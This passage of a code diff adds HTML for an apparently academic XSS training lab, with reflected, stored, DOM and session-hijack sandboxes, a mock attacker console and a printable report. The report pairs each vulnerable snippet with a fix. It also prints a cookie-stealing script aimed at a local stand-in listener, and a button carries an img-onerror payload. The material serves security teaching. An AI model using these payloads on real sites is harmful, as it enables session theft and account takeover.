+                <i class="fa-solid fa-lock text-emerald" id="browser-lock-icon"></i>
+                <span class="address-protocol">https://</span>
+                <span id="browser-address" class="address-domain">sandbox.local/search.php</span>
+              </div>
+              <div class="chrome-status-badges">
+                <span class="badge" id="browser-cookie-status">Cookie: Set</span>
+              </div>
+            </div>
+
+            <!-- Browser Viewport Container -->
+            <div class="browser-viewport">
+              
+              <!-- Reflected XSS Sandbox -->
+              <div class="viewport-lab-content active" id="sandbox-reflected">
+                <div class="sandbox-inner">
+                  <div class="sandbox-header">
+                    <h3>🔍 SimpleShop.com &bull; Product Search</h3>
+                    <p>Enter a query below to search our catalog of secure electronics.</p>
+                  </div>
+                  <div class="sandbox-search-form mt-20">
+                    <input type="text" id="reflected-search-input" class="form-input" placeholder="Search electronics (e.g. camera, phone, laptop)..." value="Camera">
+                    <button id="reflected-search-btn" class="btn btn-primary">Search</button>
+                  </div>
+                  <div class="sandbox-results-panel mt-30">
+                    <div id="reflected-output-container" class="search-result-message">
+                      No search query submitted yet.
+                    </div>
+                    <div class="products-grid mt-20">
+                      <div class="product-item">
+                        <i class="fa-solid fa-camera product-pic"></i>
+                        <div class="product-info">
+                          <h6>Pro DSLR Camera</h6>
+                          <p class="price">$1,299</p>
+                        </div>
+                      </div>
+                      <div class="product-item">
+                        <i class="fa-solid fa-mobile-screen-button product-pic"></i>
+                        <div class="product-info">
+                          <h6>Phone Pro 15</h6>
+                          <p class="price">$999</p>
+                        </div>
+                      </div>
+                    </div>
+                  </div>
+                </div>
+              </div>
+
+              <!-- Stored XSS Sandbox -->
+              <div class="viewport-lab-content" id="sandbox-stored">
+                <div class="sandbox-inner">
+                  <div class="sandbox-header">
+                    <h3>💬 Community Feedback Portal</h3>
+                    <p>Leave a comment below. Comments are saved to database and rendered dynamically to other visitors.</p>
+                  </div>
+                  <div class="sandbox-comments-form mt-20">
+                    <div class="form-group">
+                      <label for="stored-username-input">Your Handle:</label>
+                      <input type="text" id="stored-username-input" class="form-input" value="GuestUser">
+                    </div>
+                    <div class="form-group mt-10">
+                      <label for="stored-comment-input">Your Comment:</label>
+                      <textarea id="stored-comment-input" class="form-input" rows="3" placeholder="Write feedback..."></textarea>
+                    </div>
+                    <button id="stored-submit-btn" class="btn btn-primary mt-10">Post Public Comment</button>
+                  </div>
+                  <div class="sandbox-comments-list mt-30">
+                    <h5>Latest Feedback posts:</h5>
+                    <div id="stored-comments-container" class="comments-list">
+                      <!-- Populated via Javascript -->
+                    </div>
+                    <button id="stored-reset-btn" class="btn btn-sm btn-secondary mt-10"><i class="fa-solid fa-trash"></i> Reset Comments Database</button>
+                  </div>
+                </div>
+              </div>
+
+              <!-- DOM-Based XSS Sandbox -->
+              <div class="viewport-lab-content" id="sandbox-dom">
+                <div class="sandbox-inner">
+                  <div class="sandbox-header">
+                    <h3>🗺️ User Dashboard Navigation</h3>
+                    <p>Uses client-side JavaScript to read parameters directly from URL state hash segments.</p>
+                  </div>
+                  <div class="sandbox-dashboard-body mt-20">
+                    <div class="dashboard-banner" id="dom-dashboard-banner">
+                      Welcome back, <span id="dom-username-span" class="user-highlight">Guest</span>!
+                    </div>
+                    
+                    <div class="dashboard-tiles mt-20">
+                      <div class="dash-tile">
+                        <i class="fa-solid fa-user-gear"></i>
+                        <span>Profile Setup</span>
+                      </div>
+                      <div class="dash-tile">
+                        <i class="fa-solid fa-bell"></i>
+                        <span>Notifications</span>
+                      </div>
+                      <div class="dash-tile">
+                        <i class="fa-solid fa-chart-line"></i>
+                        <span>Analytics</span>
+                      </div>
+                    </div>
+                  </div>
+                  <div class="sandbox-actions-panel mt-30">
+                    <p class="text-sm">Quick link actions (Modifies hash context directly in Javascript):</p>
+                    <div class="btn-group">
+                      <button class="btn btn-sm btn-secondary set-dom-hash" data-hash="user=Akash">Load Akash Profile</button>
+                      <button class="btn btn-sm btn-secondary set-dom-hash" data-hash="user=Vikrant">Load Vikrant Profile</button>
+                      <button class="btn btn-sm btn-secondary set-dom-hash" data-hash="user=%3Cimg%20src%3Dx%20onerror%3D%22showNotification(%27DOM%20XSS%27)%22%3E">Inject Hash Payload</button>
+                    </div>
+                  </div>
+                </div>
+              </div>
+
+              <!-- Weaponized XSS Sandbox -->
+              <div class="viewport-lab-content" id="sandbox-weaponized">
+                <div class="sandbox-inner">
+                  
+                  <!-- Viewport toggle for Weaponized Lab: App Page vs C2 Attacker Console -->
+                  <div class="weaponized-flow-tabs">
+                    <button class="weapon-tab active" data-view="app-view">Vulnerable Web Application</button>
+                    <button class="weapon-tab" data-view="c2-view" id="c2-tab-btn"><i class="fa-solid fa-terminal"></i> Attacker C2 Dashboard <span class="badge badge-rose pulse hidden" id="c2-unread-badge">!</span></button>
+                    <button class="weapon-tab" data-view="admin-panel" id="admin-panel-tab-btn" disabled><i class="fa-solid fa-lock-open"></i> Simulated Admin Panel</button>
+                  </div>
+
+                  <!-- WEB APPLICATION VIEW -->
+                  <div class="weapon-sub-view active" id="weapon-app-view">
+                    <div class="sandbox-header border-bottom">
+                      <h4>📬 Corporate Support Ticketing Board</h4>
+                      <p>Send an issue ticket directly to our Administrative staff for review. Administrative support scripts run continuously in the background.</p>
+                    </div>
+                    
+                    <div class="ticket-submit-area mt-20">
+                      <div class="form-group">
+                        <label for="weapon-ticket-title">Ticket Issue Subject:</label>
+                        <input type="text" id="weapon-ticket-title" class="form-input" value="URGENT: Broken Profile Dashboard Link">
+                      </div>
+                      <div class="form-group mt-10">
+                        <label for="weapon-ticket-body">Detailed Issue Body (Supports Rich Markdown rendering):</label>
+                        <textarea id="weapon-ticket-body" class="form-input" rows="4" placeholder="Describe the issue..."></textarea>
+                      </div>
+                      <button id="weapon-submit-btn" class="btn btn-primary mt-10">Submit Support Ticket</button>
+                    </div>
+
+                    <div class="bot-simulator-card mt-20">
+                      <div class="bot-header">
+                        <div class="bot-avatar"><i class="fa-solid fa-robot"></i></div>
+                        <div>
+                          <strong>Simulated Admin Support Bot</strong>
+                          <span class="bot-status green" id="bot-status-indicator">Idle</span>
+                        </div>
+                      </div>
+                      <p class="text-sm mt-5">The admin reviews all new support tickets inside a sandboxed viewport every 10 seconds. In vulnerable mode, the cookies do not have HttpOnly set!</p>
+                      <div class="progress-bar mt-10">
+                        <div class="progress-fill" id="bot-progress"></div>
+                      </div>
+                    </div>
+                  </div>
+
+                  <!-- ATTACKER C2 SERVER DASHBOARD -->
+                  <div class="weapon-sub-view" id="weapon-c2-view">
+                    <div class="c2-container">
+                      <div class="c2-header">
+                        <div class="c2-glow"></div>
+                        <h4>☠️ ShadowC2 - Command & Control Listener Panel</h4>
+                        <span class="text-sm text-cyan"><i class="fa-solid fa-network-wired"></i> Running port 8080</span>
+                      </div>
+                      <div class="c2-body">
+                        <div class="c2-logs-panel">
+                          <div class="panel-header">Receiver Logs:</div>
+                          <div class="c2-logs-list" id="c2-logs">
+                            <div class="c2-log-entry info">[+] Listener started on port 8080. Awaiting exfiltrated credentials...</div>
+                          </div>
+                        </div>
+                        <div class="c2-stolen-panel">
+                          <div class="panel-header">Looted Session Cookies:</div>
+                          <div class="stolen-cookies-list" id="c2-cookies">
+                            <div class="no-cookies-msg">No cookies harvested yet. Launch a script payload to steal the admin's session!</div>
+                          </div>
+                        </div>
+                      </div>
+                    </div>
+                  </div>
+
+                  <!-- ADMIN INTERNAL EXECUTIVE PANEL -->
+                  <div class="weapon-sub-view" id="weapon-admin-panel">
+                    <div class="admin-panel-box">
+                      <div class="admin-header">
+                        <h2>🔑 Internal Administrative Portal</h2>
+                        <span class="badge badge-emerald">Session: Verified Executive</span>
+                      </div>
+                      <p class="admin-intro mt-10">Welcome to executive administration system. You have bypassed password walls using stolen session parameters!</p>
+                      <div class="admin-actions-grid mt-20">
+                        <div class="action-card">
+                          <i class="fa-solid fa-users-gear text-cyan"></i>
+                          <h5>Database Backup</h5>
+                          <button class="btn btn-sm btn-accent mt-5" onclick="showNotification('Initiating entire database dump to report...', 'success')">Dump Database</button>
+                        </div>
+                        <div class="action-card">
+                          <i class="fa-solid fa-credit-card text-rose"></i>
+                          <h5>Financial Ledger</h5>
+                          <button class="btn btn-sm btn-accent mt-5" onclick="showNotification('Fetching client accounting journals...', 'info')">View Ledger</button>
+                        </div>
+                        <div class="action-card">
+                          <i class="fa-solid fa-triangle-exclamation text-yellow"></i>
+                          <h5>Override Policies</h5>
+                          <button class="btn btn-sm btn-accent mt-5" onclick="showNotification('Disabling endpoint access walls...', 'warning')">Trigger Override</button>
+                        </div>
+                      </div>
+                      <div class="flag-reward mt-20">
+                        <div class="flag-header"><i class="fa-solid fa-flag text-yellow"></i> Vulnerability Flag Discovered</div>
+                        <div class="flag-text">IITJ_CTF{XSS_TO_FULL_ADMIN_TAKEOVER_2026}</div>
+                      </div>
+                    </div>
+                  </div>
+
+                </div>
+              </div>
+
+            </div>
+
+            <!-- Collapsible Browser Developer Console -->
+            <div class="browser-console-drawer" id="browser-console">
+              <div class="console-header" id="console-header-btn">
+                <span><i class="fa-solid fa-terminal"></i> Browser Console</span>
+                <span id="console-toggle-arrow"><i class="fa-solid fa-chevron-up"></i></span>
+              </div>
+              <div class="console-body" id="console-logs-container">
+                <div class="console-log-line system">[System] Developer Console Initialized. Log entries are registered here.</div>
+              </div>
+            </div>
+          </div>
+        </main>
+
+        <!-- RIGHT SIDEBAR: PAYLOAD INJECTORS AND DEFENSE MODULES -->
+        <aside class="labs-controls-panel">
+          
+          <!-- Mode Selector (Vulnerable vs Safe Toggle) -->
+          <div class="control-card">
+            <h4>Application Shielding</h4>
+            <p class="text-sm mb-10">Toggle security layers on the target platform:</p>
+            <div class="security-toggle-container">
+              <button class="toggle-btn active vuln" id="toggle-vuln">
+                <i class="fa-solid fa-triangle-exclamation"></i> Vulnerable
+              </button>
+              <button class="toggle-btn safe" id="toggle-safe">
+                <i class="fa-solid fa-shield"></i> Defended
+              </button>
+            </div>
+            <div class="shield-explainer mt-15">
+              <div id="shield-active-details" class="shield-desc border-rose bg-rose-trans">
+                <strong class="text-rose"><i class="fa-solid fa-triangle-exclamation"></i> Shield Inactive</strong><br>
+                Raw user variables directly appended inside document templates (`innerHTML` or direct eco) without filters.
+              </div>
+            </div>
+          </div>
+
+          <!-- Payload Bank Accordion -->
+          <div class="control-card mt-20">
+            <h4>Quick Payload Injector</h4>
+            <p class="text-sm mb-10">Select a sandbox payload script to load into inputs:</p>
+            
+            <div class="payload-list" id="payload-container">
+              <!-- Dynamically populated via javascript depending on active lab -->
+            </div>
+          </div>
+
+          <!-- Realtime Code Explainer (Unsafe vs Safe side-by-side) -->
+          <div class="control-card mt-20">
+            <h4>Vulnerability Code Comparison</h4>
+            <p class="text-sm mb-10">Look under the hood of the dynamic scripts:</p>
+            <div class="tabbed-code-viewer">
+              <div class="code-tabs">
+                <button class="code-tab active" data-mode="vuln">Unsafe Code</button>
+                <button class="code-tab" data-mode="safe">Secured Code</button>
+              </div>
+              <div class="code-content-box">
+                <pre><code id="code-comparer-text" class="language-javascript">
+// Select a lab to see code comparison
+                </code></pre>
+              </div>
+            </div>
+          </div>
+
+        </aside>
+
+      </div>
+    </section>
+
+
+    <!-- TAB 3: REPORT GENERATOR -->
+    <section id="report-tab" class="tab-panel">
+      <div class="report-workspace-container">
+        
+        <!-- Interactive Form controls (Hides in Print Mode) -->
+        <div class="report-controls-card no-print">
+          <h3>Custom Academic Report Builder</h3>
+          <p>This panel allows you to customize the report context and document details. Once ready, click the main print button to generate a clean, formally formatted A4 PDF document containing your complete project findings, member listings, and code mitigations.</p>
+          
+          <div class="form-grid mt-20">
+            <div class="form-group">
+              <label for="rep-course-name">Course/Subject Title:</label>
+              <input type="text" id="rep-course-name" class="form-input" value="Advanced Web Application & Cyber Security (IITJ-2026)">
+            </div>
+            <div class="form-group">
+              <label for="rep-instructor-name">Course Instructor Name:</label>
+              <input type="text" id="rep-instructor-name" class="form-input" value="Dr. CyberSecurity Faculty Team">
+            </div>
+            <div class="form-group">
+              <label for="rep-institution">Host Institution Name:</label>
+              <input type="text" id="rep-institution" class="form-input" value="Indian Institute of Technology Jodhpur (IITJ)">
+            </div>
+            <div class="form-group">
+              <label for="rep-date">Submission Date:</label>
+              <input type="date" id="rep-date" class="form-input">
+            </div>
+          </div>
+          
+          <h4 class="mt-20">Sandbox Validation Status</h4>
+          <p class="text-sm">Verify which interactive labs you've demonstrated. Checked labs automatically load verified findings tags inside the print document:</p>
+          <div class="status-checkboxes mt-10">
+            <label class="checkbox-label">
+              <input type="checkbox" id="rep-chk-reflected" checked>
+              <span>Reflected XSS Validation Demonstrated</span>
+            </label>
+            <label class="checkbox-label mt-5">
+              <input type="checkbox" id="rep-chk-stored" checked>
+              <span>Stored XSS Validation Demonstrated</span>
+            </label>
+            <label class="checkbox-label mt-5">
+              <input type="checkbox" id="rep-chk-dom" checked>
+              <span>DOM-Based XSS Validation Demonstrated</span>
+            </label>
+            <label class="checkbox-label mt-5">
+              <input type="checkbox" id="rep-chk-weaponized" checked>
+              <span>Weaponized Session Hijack Demonstrated</span>
+            </label>
+          </div>
+          
+          <div class="report-buttons-block mt-30">
+            <button class="btn btn-primary" id="btn-print-report">
+              <i class="fa-solid fa-file-pdf"></i> Generate PDF / Print Report
+            </button>
+            <button class="btn btn-secondary" id="btn-reset-report">
+              <i class="fa-solid fa-rotate-left"></i> Reset Report Details
+            </button>
+          </div>
+        </div>
+
+        <!-- PRINTABLE ACADEMIC REPORT AREA -->
+        <!-- Fully stylized in Styles.css to fit standard clean margins -->
+        <article class="academic-report-document" id="printable-report">
+          
+          <!-- Page 1: Title Page -->
+          <div class="report-page title-page">
+            <div class="report-watermark">IIT JODHPUR</div>
+            <div class="academic-crest">
+              <i class="fa-solid fa-shield-halved"></i>
+            </div>
+            
+            <div class="report-university" id="print-view-institution">INDIAN INSTITUTE OF TECHNOLOGY JODHPUR</div>
+            <div class="report-course" id="print-view-course">Advanced Web Application & Cyber Security</div>
+            
+            <div class="report-separator"></div>
+            
+            <h1 class="report-main-title">Interactive Cross-Site Scripting (XSS)<br>Analysis, Lab Sandbox Audits, &amp;<br>Prevention Mechanisms</h1>
+            <p class="report-subtitle">A Comprehensive Academic &amp; Technical Security Report</p>
+            
+            <div class="report-metadata-box">
+              <div class="meta-row">
+                <span class="meta-label">Project Team:</span>
+                <span class="meta-val">Project Team #13</span>
+              </div>
+              <div class="meta-row">
+                <span class="meta-label">Instructor:</span>
+                <span class="meta-val" id="print-view-instructor">Dr. CyberSecurity Faculty Team</span>
+              </div>
+              <div class="meta-row">
+                <span class="meta-label">Date Generated:</span>
+                <span class="meta-val" id="print-view-date">2026-05-31</span>
+              </div>
+            </div>
+
+            <div class="team-roster-title">PROJECT TEAM MEMBER ROSTER</div>
+            <table class="roster-table">
+              <thead>
+                <tr>
+                  <th>S.No</th>
+                  <th>Member Name</th>
+                  <th>Roll Number</th>
+                  <th>Core Project Role Contributions</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>1</td>
+                  <td><strong>Ankit Purohit</strong></td>
+                  <td>G25AIT2011</td>
+                  <td>Research Lead, XSS Attack Vectors Analyst</td>
+                </tr>
+                <tr>
+                  <td>2</td>
+                  <td><strong>Manoj Godara</strong></td>
+                  <td>G25AIT2060</td>
+                  <td>Stored XSS Sandbox Architect & Database Simulator</td>
+                </tr>
+                <tr>
+                  <td>3</td>
+                  <td><strong>Akash Deep</strong></td>
+                  <td>G25AIT2006</td>
+                  <td>DOM-based Client Script Auditor & Lab Designer</td>
+                </tr>
+                <tr>
+                  <td>4</td>
+                  <td><strong>Aalekh Rai</strong></td>
+                  <td>G25AIT2002</td>
+                  <td>Reflected XSS Flow Control & Coding Logic Specialist</td>
+                </tr>
+                <tr>
+                  <td>5</td>
+                  <td><strong>Md Umar Sharief</strong></td>
+                  <td>G25AIT2065</td>
+                  <td>Report Compilation, Framework, & Slide Deck Designer</td>
+                </tr>
+                <tr>
+                  <td>6</td>
+                  <td><strong>Anu Kumar</strong></td>
+                  <td>G25AIT2016</td>
+                  <td>Testing Coordinator, Manual Payload Quality Control</td>
+                </tr>
+                <tr>
+                  <td>7</td>
+                  <td><strong>Vikrant Rathor</strong></td>
+                  <td>G25AIT2124</td>
+                  <td>Weaponized Exploit Chain & Administrative Bot Specialist</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <div class="page-break"></div>
+
+          <!-- Page 2: Executive Summary & Overview -->
+          <div class="report-page content-page">
+            <h3 class="section-title">1. Executive Summary &amp; Overview</h3>
+            <div class="section-divider"></div>
+            
+            <p>Cross-Site Scripting (XSS) represents a fundamental security vulnerability affecting dynamic web contexts. It is categorized prominently in the <strong>OWASP Top 10</strong> database and operates by circumventing the client's Web Browser Trust Boundary. When web platforms render inputs supplied by untrusted parties directly to clients without context-aware translation, modern browsers treat the input syntax blocks as legitimate executable code directives. Executed in the context of the user’s session, attacker-defined scripts can fully access cookie variables, session authentication values, and DOM structures.</p>
+            
+            <p>This report documents the academic research, architectural sandboxes, and verification systems executed by <strong>Project Team #13</strong>. Using a custom cyber-security lab sandbox environment, the team implemented, examined, and successfully defended four core exploitation avenues: <em>Reflected XSS</em>, <em>Stored XSS</em>, <em>DOM-Based XSS</em>, and an end-to-end <em>Weaponized Session Hijack Exploit Chain</em>.</p>
+            
+            <div class="highlight-block">
+              <strong>Core Objective:</strong> Provide robust proof-of-concept demonstrations of client-side execution vectors, examine dynamic execution payloads, and detail context-specific secure coding preventions to mitigate critical vulnerabilities.
+            </div>
+
+            <h4 class="subsection-title mt-20">1.1 Core XSS Taxonomy Comparisons</h4>
+            <table class="report-data-table">
+              <thead>
+                <tr>
+                  <th>Vulnerability Vector</th>
+                  <th>Payload Source Location</th>
+                  <th>Execution Triggers</th>
+                  <th>Server Visibility</th>
+                  <th>Business Impact Level</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><strong>Reflected XSS</strong></td>
+                  <td>URL Context Parameters</td>
+                  <td>Hyperlink / Form Submit clicks</td>
+                  <td>High (visible in request URL)</td>
+                  <td>Medium-High</td>
+                </tr>
+                <tr>
+                  <td><strong>Stored XSS</strong></td>
+                  <td>Persistent Storage (DB/Log)</td>
+                  <td>Page visiting / data render</td>
+                  <td>High (stored inside servers)</td>
+                  <td>Critical</td>
+                </tr>
+                <tr>
+                  <td><strong>DOM-Based XSS</strong></td>
+                  <td>Browser location hashes / inputs</td>
+                  <td>Client script parsing</td>
+                  <td>Zero (Client-side execution)</td>
+                  <td>High</td>
+                </tr>
+                <tr>
+                  <td><strong>Weaponized XSS</strong></td>
+                  <td>Chained comment-DB / session</td>
+                  <td>Admin bot automated views</td>
+                  <td>High to Low (exfiltrates assets)</td>
+                  <td>Highest (Loss of control)</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <div class="page-break"></div>
+
+          <!-- Page 3: Lab Analysis Findings -->
+          <div class="report-page content-page">
+            <h3 class="section-title">2. Sandbox Testing &amp; Vulnerability Lab Analysis</h3>
+            <div class="section-divider"></div>
+            
+            <p>Project Team #13 completed custom lab operations to audit, document, and remediate standard injection points. Below are the individual laboratory details and validated security audits.</p>
+            
+            <!-- Reflected Lab Status Box -->
+            <div class="lab-audit-box" id="audit-reflected-box">
+              <div class="audit-badge verified"><i class="fa-solid fa-circle-check"></i> Lab 01 - Reflected XSS Validated</div>
+              <h4 class="mt-10">2.1 Lab 01 Audit: Reflected XSS Analysis</h4>
+              <p class="text-sm mt-5"><strong>Testing Entry Point:</strong> Product Search input fields inside `search.php?q=Payload` query variables.</p>
+              <p class="text-sm"><strong>Vulnerable Action:</strong> Raw value injection directly compiled back into the dynamic results block via innerHTML wrappers.</p>
+              <div class="code-pair-container-print mt-10">
+                <div class="code-box-print header-red">Unsafe (Vulnerable):</div>
+                <pre><code>let query = input.value;
+outputBlock.innerHTML = `Result for: "${query}"`; // Vulnerable to tag compilation</code></pre>
+              </div>
+              <div class="code-pair-container-print mt-5">
+                <div class="code-box-print header-green">Mitigated (Secure):</div>
+                <pre><code>let query = input.value;
+outputBlock.textContent = `Result for: "${query}"`; // textContent automatically escapes tags</code></pre>
+              </div>
+            </div>
+
+            <!-- Stored Lab Status Box -->
+            <div class="lab-audit-box mt-20" id="audit-stored-box">
+              <div class="audit-badge verified"><i class="fa-solid fa-circle-check"></i> Lab 02 - Stored XSS Validated</div>
+              <h4 class="mt-10">2.2 Lab 02 Audit: Persistent / Stored XSS Analysis</h4>
+              <p class="text-sm mt-5"><strong>Testing Entry Point:</strong> Persistent Guest Feedback comments database and textareas.</p>
+              <p class="text-sm"><strong>Vulnerable Action:</strong> Feed inputs saved to LocalStorage database tables and outputted to the comment wall using raw dynamic content elements.</p>
+              <div class="code-pair-container-print mt-10">
+                <div class="code-box-print header-red">Unsafe (Vulnerable):</div>
+                <pre><code>comments.forEach(c => {
+  div.innerHTML = `<span class="user">${c.user}</span>: ${c.comment}`; // Executable dynamic markdown
+});</code></pre>
+              </div>
+              <div class="code-pair-container-print mt-5">
+                <div class="code-box-print header-green">Mitigated (Secure):</div>
+                <pre><code>comments.forEach(c => {
+  let userSpan = document.createElement('span');
+  userSpan.textContent = c.user; // Secure text nodes
+  let textNode = document.createTextNode(`: ${c.comment}`);
+  div.appendChild(userSpan); div.appendChild(textNode);
+});</code></pre>
+              </div>
+            </div>
+          </div>
+
+          <div class="page-break"></div>
+
+          <!-- Page 4: DOM and Weaponized Lab Analysis -->
+          <div class="report-page content-page">
+            <h3 class="section-title">2. Sandbox Testing &amp; Vulnerability Lab Analysis (Cont.)</h3>
+            <div class="section-divider"></div>
+
+            <!-- DOM Lab Status Box -->
+            <div class="lab-audit-box" id="audit-dom-box">
+              <div class="audit-badge verified"><i class="fa-solid fa-circle-check"></i> Lab 03 - DOM-Based XSS Validated</div>
+              <h4 class="mt-10">2.3 Lab 03 Audit: DOM-Based XSS Analysis</h4>
+              <p class="text-sm mt-5"><strong>Testing Source Element:</strong> Browser client-side URL location parameter parsing variables (`location.hash`).</p>
+              <p class="text-sm"><strong>Vulnerable Sink Element:</strong> Active client script reads input variables and writes them to page structures via `innerHTML` sinks.</p>
+              <div class="code-pair-container-print mt-10">
+                <div class="code-box-print header-red">Unsafe (Vulnerable):</div>
+                <pre><code>let hashUser = window.location.hash.split("user=")[1];
+document.getElementById("user-span").innerHTML = decodeURIComponent(hashUser); // Unsafe sink</code></pre>
+              </div>
+              <div class="code-pair-container-print mt-5">
+                <div class="code-box-print header-green">Mitigated (Secure):</div>
+                <pre><code>let hashUser = window.location.hash.split("user=")[1];
+document.getElementById("user-span").textContent = decodeURIComponent(hashUser); // Secure sink</code></pre>
+              </div>
+            </div>
+
+            <!-- Weaponized Lab Status Box -->
+            <div class="lab-audit-box mt-20" id="audit-weaponized-box">
+              <div class="audit-badge verified"><i class="fa-solid fa-circle-check"></i> Lab 04 - Weaponized Exploit Chain Analysis</div>
+              <h4 class="mt-10">2.4 Lab 04 Audit: Session Theft &amp; Admin Takeover Exploit Chain</h4>
+              <p class="text-sm mt-5"><strong>Exploit Scenario Details:</strong> An attacker injects persistent cookie hijacking scripts inside dynamic admin ticketing posts. A simulated background administrator bot opens the tickets, automatically executing the payload and exfiltrating their session authentication cookie values (`session_token`) to a mock adversary listener server on port 8080. The attacker retrieves the cookie, overrides their session, and gains unauthorized administrative privileges.</p>
+              <div class="exploit-chain-graphic">
+                <div class="print-node">Attacker crafts payload script &rarr; Ticket posted &rarr; Admin views ticket &rarr; Script triggers &rarr; Cookie sent to C2 on port 8080 &rarr; Attacker hijacks admin panel</div>
+              </div>
+              <p class="text-sm mt-10"><strong>Weaponized Attack Script Payload Sample:</strong></p>
+              <pre class="bg-dark-print"><code>&lt;script&gt;
+  let exfil = "http://localhost:8080/c2?cookie=" + encodeURIComponent(document.cookie);
+  new Image().src = exfil; // Silent cross-origin exfiltration
+&lt;/script&gt;</code></pre>
+            </div>
+          </div>
+
+          <div class="page-break"></div>
+
+          <!-- Page 5: Modern Preventative Architectures & Coding Matrices -->
+          <div class="report-page content-page">
+            <h3 class="section-title">3. Secure Programming Architectures &amp; Controls</h3>
+            <div class="section-divider"></div>
+            
+            <p>Modern defense in depth strategy mandates combining multiple defensive control points. Relying exclusively on lone sanitization loops is insufficient to mitigate client-side threat landscapes. Project Team #13 recommends the following engineering guidelines to permanently prevent Cross-Site Scripting exposures:</p>
+
+            <h4 class="subsection-title">3.1 Context-Aware Encoding Rules</h4>
+            <p class="text-sm">User inputs must undergo character translations based on where they reside in the browser document layout:</p>
+            <table class="report-data-table font-sm">
+              <thead>
+                <tr>
+                  <th>Target HTML Context</th>
+                  <th>Raw Character</th>
+                  <th>Safe Escaped Entity</th>
+                  <th>Engineering Rationale</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><strong>HTML Body</strong></td>
+                  <td>`&lt;` and `&gt;`</td>
+                  <td>`&amp;lt;` and `&amp;gt;`</td>
+                  <td>Blocks the browser engine from compiling characters as tag structures.</td>
+                </tr>
+                <tr>
+                  <td><strong>HTML Attribute</strong></td>
+                  <td>`"` and `'`</td>
+                  <td>`&amp;quot;` and `&amp;#x27;`</td>
+                  <td>Prevents input strings from breaking out of attributes boundaries.</td>
+                </tr>
+                <tr>
+                  <td><strong>JavaScript Block</strong></td>
+                  <td>`"` and `\`</td>
+                  <td>`\x22` and `\x5C`</td>
+                  <td>Halts strings termination inside client variable declarations.</td>
+                </tr>
+                <tr>
+                  <td><strong>URI URL string</strong></td>
+                  <td>non-alphanumeric</td>
+                  <td>`%HH` (Hexadecimal URL code)</td>
+                  <td>Blocks protocol jumps (such as `javascript:alert(1)` overrides).</td>
+                </tr>
+              </tbody>
+            </table>
+
+            <h4 class="subsection-title mt-20">3.2 Advanced Structural Shielding Controls</h4>
+            
+            <div class="shield-point-print">
+              <h5>1. Setting Secure Cookie Directives</h5>
+              <p>Session cookies must be locked down to prevent client accessibility by setting standard attributes on the server:</p>
+              <ul>
+                <li><code>HttpOnly</code>: Explicitly blocks browser scripting APIs from accessing variables via `document.cookie` calls. This blocks Lab 04 session thefts completely.</li>
+                <li><code>Secure</code>: Enforces encryption by limiting cookie transmissions solely to SSL/TLS HTTPS protocols.</li>
+                <li><code>SameSite=Strict</code>: Stops browser environments from forwarding cookies along with cross-origin navigation requests, mitigating CSRF side channels.</li>
+              </ul>
+            </div>
+
+            <div class="shield-point-print mt-10">
+              <h5>2. Declaring Content Security Policy (CSP) Headers</h5>
+              <p>Applications should ship with a modern HTTP `Content-Security-Policy` header defining safe execution coordinates. A robust standard header profile includes:</p>
+              <pre class="bg-dark-print"><code>Content-Security-Policy: default-src 'self'; script-src 'self' https://trustedscripts.org; object-src 'none';</code></pre>
+              <p class="text-sm">This policy locks execution scopes to local origin paths, completely blocks arbitrary inline code tags, and prevents scripts from sending session credentials to unknown servers.</p>
+            </div>
+          </div>
+
+          <div class="page-break"></div>
+
+          <!-- Page 6: Compliance Validation & Sign-off -->
+          <div class="report-page content-page">
+            <h3 class="section-title">4. Compliance, References, &amp; Team Sign-Off</h3>
+            <div class="section-divider"></div>
+            
+            <h4 class="subsection-title">4.1 Security Compliance Mapping</h4>
+            <p>Our lab testing framework, coding methodologies, and validation architectures fully align with national and global development standards:</p>
+            <ul>
+              <li><strong>CWE-79 Compliance:</strong> Directly mitigates Common Weakness Enumeration 79 (Improper Neutralization of Input During Web Page Generation).</li>
+              <li><strong>OWASP MASVS / ASVS V5:</strong> Integrates robust context-aware output encoding (ASVS V5.2.1) and enforces modern transport safety layers.</li>
+              <li><strong>ISO/IEC 27001 Security Controls:</strong> Supports dynamic application-layer testing and secure development lifecycle controls.</li>
+            </ul>
+
+            <h4 class="subsection-title mt-20">4.2 Professional Reference Sources</h4>
+            <ol class="report-references">
+              <li>OWASP Foundation. "OWASP Top 10 - Web Application Injection Vulnerabilities." (2021/2026). <a href="https://owasp.org/www-project-top-ten/">https://owasp.org/www-project-top-ten/</a></li>
+              <li>OWASP Foundation. "Cross-Site Scripting Prevention Cheat Sheet." <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html">https://cheatsheetseries.owasp.org/cheatsheets/</a></li>
+              <li>CWE Database. "CWE-79: Improper Neutralization of Input During Web Page Generation ('Cross-Site Scripting')." MITRE. <a href="https://cwe.mitre.org/data/definitions/79.html">https://cwe.mitre.org/data/definitions/79.html</a></li>
+              <li>Mozilla Developer Network. "Content Security Policy (CSP) Directives and MDN Client Sinks." <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP">https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP</a></li>
+            </ol>
+
+            <h4 class="subsection-title mt-30">4.3 Laboratory Sign-Off &amp; Peer Verification</h4>
+            <p>By executing these validation procedures, the following research participants formally certify that the vulnerabilities were successfully demonstrated, analyzed, and mitigated under both vulnerable sandboxes and secure engineering control modes.</p>
+
+            <table class="signatures-table mt-20">
+              <thead>
+                <tr>
+                  <th>Team Member Roll</th>
+                  <th>Academic Signature Hash</th>
+                  <th>Audit Date</th>
+                  <th>Vulnerability Verification Status</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>G25AIT2011 (Ankit)</td>
+                  <td><code>sha256:8f2a...c0d1</code></td>
+                  <td>31-May-2026</td>
+                  <td><span class="text-green"><i class="fa-solid fa-circle-check"></i> Passed Security Audit</span></td>
+                </tr>
+                <tr>
+                  <td>G25AIT2060 (Manoj)</td>
+                  <td><code>sha256:49bd...13aa</code></td>
+                  <td>31-May-2026</td>
+                  <td><span class="text-green"><i class="fa-solid fa-circle-check"></i> Passed Security Audit</span></td>
+                </tr>
+                <tr>
+                  <td>G25AIT2006 (Akash)</td>
